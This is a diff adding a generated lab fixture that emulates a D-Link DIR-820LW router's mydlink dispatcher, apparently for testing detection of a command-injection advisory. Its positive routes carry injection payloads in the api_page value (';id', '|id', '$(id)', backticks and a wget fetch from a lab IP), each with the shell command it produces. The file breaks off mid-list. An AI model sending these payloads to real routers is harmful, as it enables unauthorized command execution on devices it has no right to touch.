@@ -1,0 +1,885 @@
+{
+ "api_page_escaping": false,
+ "app": "app/ncc2.py",
+ "app_sha256": "97181cf28d56f411c92c925e9db0f5c22189be76228ab81860453841082c7cbb",
+ "arm": "vuln",
+ "build": "the firmware as D-Link shipped it: the mydlink dispatcher interpolates api_page into the log command without escaping it. That is the advisory's whole mechanism - \"builds its unknown-page log command from the separately supplied api_page value, so unescaped shell metacharacters reach a system() call\" - and it is command_line(..., escaping=False) in app/ncc2.py.",
+ "catch_all": [
+  "404",
+  "<!DOCTYPE html>\n<html><head><title>Not Found</title></head>\n<body>Not Found</body></html>\n"
+ ],
+ "cve": "CVE-2026-151073",
+ "dispatcher_pages": {
+  "/mydlink/mydlink_api.asp": {
+   "api_page_escaping": false,
+   "fallback": [
+    "200",
+    "<!DOCTYPE html>\n<html><head><title>myDlink</title></head>\n<body><!-- ncc2 dispatcher entry page. The firmware's markup for this page is not published (the advisory gives the function name, not the file), so a request without api_name is answered with the page and no command is built. --></body></html>\n"
+   ],
+   "source": "the advisory's endpoint glob /mydlink/*.asp; this spelling is the file the vulnerable function lives in (callback_ccp_mydlink_api) with the extension the advisory's glob gives it - see gen_store_entry.py's PROVENANCE['asp_page']"
+  },
+  "/mydlink/setstatus.asp": {
+   "api_page_escaping": false,
+   "fallback": [
+    "200",
+    "<!DOCTYPE html>\n<html><head><title>myDlink</title></head>\n<body><!-- ncc2 dispatcher page (setstatus). --></body></html>\n"
+   ],
+   "source": "the same /mydlink/*.asp class as the page above, taken from the payload family's own request line (`GET /mydlink/setstatus.asp?...`), so the .asp class in the entry's regex has a second declared member"
+  },
+  "/mydlink_api.ccp": {
+   "api_page_escaping": false,
+   "fallback": [
+    "200",
+    "<!-- ncc2 callback endpoint (callback_ccp_mydlink_api). A POST whose body carries api_name is a dispatch; an empty or unrelated body is answered with this stub. -->\n"
+   ],
+   "source": "quoted from CVE-2023-25282 / VDB-223146 for the same ncc2 dispatcher on the DIR-820L(A1) firmware family, and the endpoint the published payload family posts callback_ccp_mydlink_api requests to"
+  }
+ },
+ "entry_sha256": "73e314caef56cd715b2d30ea00d632b52fb7ea032c57922f5bf467aa75d71c87",
+ "firmware": "1.01ALB12",
+ "generated_by": "lab/dlink-151073/build-vhost.py",
+ "logfile": "/var/log/mydlink_api.log",
+ "product": "D-Link DIR-820LW rev A1",
+ "routes": [
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x;id</page><user></user><ncc2_command>echo x;id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\">eAo=</command_stdout></mydlink>",
+   "body_sha256": "1bfeba0bd1ffed1c255d8f35ce9a26d1c2a4634884b1d9c29c662c2f6b187731",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x;id",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x;id</page><user></user><ncc2_command>echo x;id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\">eAo=</command_stdout></mydlink>",
+   "body_sha256": "1bfeba0bd1ffed1c255d8f35ce9a26d1c2a4634884b1d9c29c662c2f6b187731",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x;id",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x%3Bid",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x%3Bid</page><user></user><ncc2_command>echo x;id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\">eAo=</command_stdout></mydlink>",
+   "body_sha256": "70e1bb4649eb351bda8b3c9316ff8c4aeff06bdef0ecf5641b3c6599fb91c2ac",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x%3Bid",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x%3Bid",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x%3Bid</page><user></user><ncc2_command>echo x;id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\">eAo=</command_stdout></mydlink>",
+   "body_sha256": "70e1bb4649eb351bda8b3c9316ff8c4aeff06bdef0ecf5641b3c6599fb91c2ac",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x%3Bid",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "%22;id%3B",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>%22;id%3B</page><user></user><ncc2_command>echo \";id; &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "a4c88f4813d76eade39f520135f66ba98bcdfa12109ff89694dd3613c5bac7ed",
+   "command": "echo \";id; >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=%22;id%3B",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "%22;id%3B",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>%22;id%3B</page><user></user><ncc2_command>echo \";id; &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "a4c88f4813d76eade39f520135f66ba98bcdfa12109ff89694dd3613c5bac7ed",
+   "command": "echo \";id; >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=%22;id%3B",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "\";id;\"",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>\";id;\"</page><user></user><ncc2_command>echo \";id;\" &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "6dccf1e39dac4b28cc86deca5e85745d365385507d5d2c1d8cf8bca66483a342",
+   "command": "echo \";id;\" >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=\";id;\"",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "\";id;\"",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>\";id;\"</page><user></user><ncc2_command>echo \";id;\" &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "6dccf1e39dac4b28cc86deca5e85745d365385507d5d2c1d8cf8bca66483a342",
+   "command": "echo \";id;\" >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=\";id;\"",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "\";wget${IFS}http://10.30.0.100:9988/2.txt;\"",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>\";wget${IFS}http://10.30.0.100:9988/2.txt;\"</page><user></user><ncc2_command>echo \";wget${IFS}http://10.30.0.100:9988/2.txt;\" &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "a5d65a892149143b9e83a7008818e2c39cc399f96691d46fe2275dfbfe9374a2",
+   "command": "echo \";wget${IFS}http://10.30.0.100:9988/2.txt;\" >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=\";wget${IFS}http://10.30.0.100:9988/2.txt;\"",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "\";wget${IFS}http://10.30.0.100:9988/2.txt;\"",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>\";wget${IFS}http://10.30.0.100:9988/2.txt;\"</page><user></user><ncc2_command>echo \";wget${IFS}http://10.30.0.100:9988/2.txt;\" &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "a5d65a892149143b9e83a7008818e2c39cc399f96691d46fe2275dfbfe9374a2",
+   "command": "echo \";wget${IFS}http://10.30.0.100:9988/2.txt;\" >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=\";wget${IFS}http://10.30.0.100:9988/2.txt;\"",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x|id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x|id</page><user></user><ncc2_command>echo x|id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "03981a319296ce5a93b05496f21422c6c2e92fde4ebe157b8a755bc6732812a1",
+   "command": "echo x|id >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x|id",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x|id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x|id</page><user></user><ncc2_command>echo x|id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "03981a319296ce5a93b05496f21422c6c2e92fde4ebe157b8a755bc6732812a1",
+   "command": "echo x|id >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x|id",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x%60uname%20-a%60",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x%60uname%20-a%60</page><user></user><ncc2_command>echo x`uname -a` &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "c4aadc4ce098b2ad7aaa477ccb375679888b3ae0f0afe9b18c55dc2bdaba04f1",
+   "command": "echo x`uname -a` >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x%60uname%20-a%60",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x%60uname%20-a%60",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x%60uname%20-a%60</page><user></user><ncc2_command>echo x`uname -a` &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "c4aadc4ce098b2ad7aaa477ccb375679888b3ae0f0afe9b18c55dc2bdaba04f1",
+   "command": "echo x`uname -a` >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x%60uname%20-a%60",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x$(id)",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x$(id)</page><user></user><ncc2_command>echo x$(id) &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "c16de3175c7bc604e814decbf56b3f15d37def1d300d02f25ee2d82e01c5d2e1",
+   "command": "echo x$(id) >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x$(id)",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x$(id)",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>x$(id)</page><user></user><ncc2_command>echo x$(id) &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "c16de3175c7bc604e814decbf56b3f15d37def1d300d02f25ee2d82e01c5d2e1",
+   "command": "echo x$(id) >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x$(id)",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>LOGIN</api_name><page>x;id</page><user></user><ncc2_command>echo x;id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\">eAo=</command_stdout></mydlink>",
+   "body_sha256": "35f1d0098cd5d9f394e4a7d9665d02649b3b4c0cab4e2d04cde7ab1efbdc2aa6",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=LOGIN&api_page=x;id",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>LOGIN</api_name><page>x;id</page><user></user><ncc2_command>echo x;id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\">eAo=</command_stdout></mydlink>",
+   "body_sha256": "35f1d0098cd5d9f394e4a7d9665d02649b3b4c0cab4e2d04cde7ab1efbdc2aa6",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=LOGIN&api_page=x;id",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x%3Bid",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>Login</api_name><page>x%3Bid</page><user></user><ncc2_command>echo x;id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\">eAo=</command_stdout></mydlink>",
+   "body_sha256": "eb4a282fa8cdeb3180655af49d2163a5a5239b08ca97fb1f233755aa2d44c156",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=Login&api_page=x%3Bid",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x%3Bid",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>Login</api_name><page>x%3Bid</page><user></user><ncc2_command>echo x;id &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\">eAo=</command_stdout></mydlink>",
+   "body_sha256": "eb4a282fa8cdeb3180655af49d2163a5a5239b08ca97fb1f233755aa2d44c156",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=Login&api_page=x%3Bid",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "main.html",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>main.html</page><user></user><ncc2_command>echo main.html &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "c345b7eedb45599798a85afc04edbfcad52e4b0c81b09fe64cfaf68a8b2bae2b",
+   "command": "echo main.html >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=main.html",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "main.html",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>main.html</page><user></user><ncc2_command>echo main.html &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "c345b7eedb45599798a85afc04edbfcad52e4b0c81b09fe64cfaf68a8b2bae2b",
+   "command": "echo main.html >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=main.html",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "main",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>main</page><user></user><ncc2_command>echo main &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "bfefa7a74a822921a07260f2ade7b7b80ec9ccb1e6f720af03e10cf0dbbc4c29",
+   "command": "echo main >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=main",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "main",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>main</page><user></user><ncc2_command>echo main &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "bfefa7a74a822921a07260f2ade7b7b80ec9ccb1e6f720af03e10cf0dbbc4c29",
+   "command": "echo main >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=main",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "index.html",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>index.html</page><user></user><ncc2_command>echo index.html &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "29f4d9d6151de791ea7813441b07373c014a424cddcff0a232d32357d354ac54",
+   "command": "echo index.html >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=index.html",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "index.html",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>index.html</page><user></user><ncc2_command>echo index.html &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "29f4d9d6151de791ea7813441b07373c014a424cddcff0a232d32357d354ac54",
+   "command": "echo index.html >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=index.html",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "setstatus.html",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>setstatus.html</page><user></user><ncc2_command>echo setstatus.html &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "a44a08a063b571c9b9b51999766ef26639dd4a9b88867e206aa97ad063b43af2",
+   "command": "echo setstatus.html >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=setstatus.html",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "setstatus.html",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page>setstatus.html</page><user></user><ncc2_command>echo setstatus.html &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "a44a08a063b571c9b9b51999766ef26639dd4a9b88867e206aa97ad063b43af2",
+   "command": "echo setstatus.html >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=setstatus.html",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page></page><user></user><ncc2_command>echo  &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "0b409f8a280d2738d113a358df1ec0e61bf76cf1276fe7809f530fb9566a03aa",
+   "command": "echo  >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>login</api_name><page></page><user></user><ncc2_command>echo  &gt;&gt; /var/log/mydlink_api.log</ncc2_command><command_stdout encoding=\"base64\"></command_stdout></mydlink>",
+   "body_sha256": "0b409f8a280d2738d113a358df1ec0e61bf76cf1276fe7809f530fb9566a03aa",
+   "command": "echo  >> /var/log/mydlink_api.log",
+   "command_stdout": "",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=",
+   "status": 200,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>setconfig</api_name><page></page><user>anonymous</user></mydlink>",
+   "body_sha256": "cde214699f7bf8030742b3e449887e47cba9f26bf7c7ab08bf0d2aaecc5b7043",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=setconfig&api_page=x;id",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 401,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>setconfig</api_name><page></page><user>anonymous</user></mydlink>",
+   "body_sha256": "cde214699f7bf8030742b3e449887e47cba9f26bf7c7ab08bf0d2aaecc5b7043",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=setconfig&api_page=x;id",
+   "status": 401,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>getconfig</api_name><page></page><user>anonymous</user></mydlink>",
+   "body_sha256": "255e0290f42e53ea4df21134e6a1b879c0bb8e80ff4ac7b19ceb49e8c6139a29",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=getconfig&api_page=x;id",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 401,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>getconfig</api_name><page></page><user>anonymous</user></mydlink>",
+   "body_sha256": "255e0290f42e53ea4df21134e6a1b879c0bb8e80ff4ac7b19ceb49e8c6139a29",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=getconfig&api_page=x;id",
+   "status": 401,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "api_page": "x;id",
+   "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<mydlink><status>0</status><api_name>reboot</api_name><page></page><user>anonymous</user></mydlink>",
+   "body_sha256": "667160bd183f972c2c9d49164cd0fc4b0db2c1bb24538673c2e3f66785ea38a6",
+   "command": "echo x;id >> /var/log/mydlink_api.log",
+   "command_stdout": "x\n",
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=reboot&api_page=x;id",
+   "response_headers": {
+    "Content-Type": "application/xml; charset=utf-8",
+    "Server": "ncc2/1.01ALB12",
+    "X-Frame-Options": "SAMEORIGINS"
+   },
+   "status": 401,
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
